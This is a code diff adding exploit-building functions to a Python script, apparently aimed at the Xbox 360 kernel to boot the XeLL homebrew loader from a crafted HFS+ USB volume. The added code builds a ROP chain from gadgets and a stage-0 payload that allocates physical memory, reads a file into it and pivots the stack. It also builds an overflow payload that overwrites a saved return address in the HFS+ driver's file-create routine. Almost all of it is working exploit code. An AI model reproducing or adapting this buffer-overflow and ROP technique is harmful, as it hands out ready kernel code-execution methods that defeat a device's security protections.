@@ -4,6 +4,78 @@ import os
 import struct
 import subprocess
 
+from gadgets import *
+import iptv
+
+# The USB chain occupies a dedicated physical window.
+CHAIN_PHYS = 0x04000000
+CHAIN_BASE = iptv.PHYS_WINDOW + CHAIN_PHYS
+KERNEL_SYSUPDATE_PATH = 0x8004090C
+OVERFLOW_SAVED_LR_OFF = 0x25A
+OVERFLOW_STAGE_OFF = 0x262
+OVERFLOW_LENGTH = 0x800
+CHAIN_SCRATCH_SIZE = 0x8000
+
+
+def chain_start_offset(file_path=iptv.XELL_PATH):
+    """Return the ROP chain offset within the USB chain blob."""
+    data_bytes, _ = iptv.build_data_segment(0, file_path)
+    return len(data_bytes) + CHAIN_SCRATCH_SIZE + 8
+
+
+CHAIN_START_OFF = chain_start_offset()
+CHAIN_START = CHAIN_BASE + CHAIN_START_OFF
+
+
+def build_chain():
+    data, rop = iptv.build_data_and_chain(CHAIN_BASE)
+    landing = struct.pack(">II", GADGETS["rest31"], 0)
+    chain = data + b"\x00" * CHAIN_SCRATCH_SIZE + landing + rop
+    if chain[CHAIN_START_OFF - 8 : CHAIN_START_OFF - 4] != struct.pack(
+        ">I", GADGETS["rest31"]
+    ):
+        raise RuntimeError(f"chain pivot pair is not at {CHAIN_START_OFF - 8:#x}")
+    return chain
+
+
+def build_stage0():
+    b = iptv.Builder()
+    m_call_func(
+        b,
+        FUNCS["MmAllocatePhysicalMemoryEx"],
+        r3=1,
+        r4=0x10000,
+        r5=iptv.PAGE_LARGE_PROTECT,
+        r6=CHAIN_PHYS,
+        r7=CHAIN_PHYS + 0x10000,
+        r8=0x1000,
+    )
+    m_call_func(
+        b,
+        FUNCS["XeKeysReadFile"],
+        r3=KERNEL_SYSUPDATE_PATH,
+        r4=CHAIN_BASE,
+        r5=0x10000,
+        r6=0,
+        r7=0,
+    )
+    m_call_func(b, GADGETS["pivot"], r8=0x9030)
+    b.add(CHAIN_START)
+    return b.to_bytes()
+
+
+def build_overflow_payload():
+    # HfspFsdCreate saved LR and stage-0 offsets from the name buffer.
+    stage = build_stage0()
+    payload = bytearray(OVERFLOW_LENGTH)
+    payload[OVERFLOW_SAVED_LR_OFF : OVERFLOW_SAVED_LR_OFF + 4] = struct.pack(
+        ">I", GADGETS["rest31"]
+    )
+    payload[OVERFLOW_STAGE_OFF : OVERFLOW_STAGE_OFF + len(stage)] = stage
+    if OVERFLOW_STAGE_OFF + len(stage) > OVERFLOW_LENGTH:
+        raise RuntimeError("stage-0 does not fit in the HFS+ record")
+    return bytes(payload)
+
 
 def make_volume(work, chain, xell):
     """Create the HFS+ volume with xell and the chain blob."""
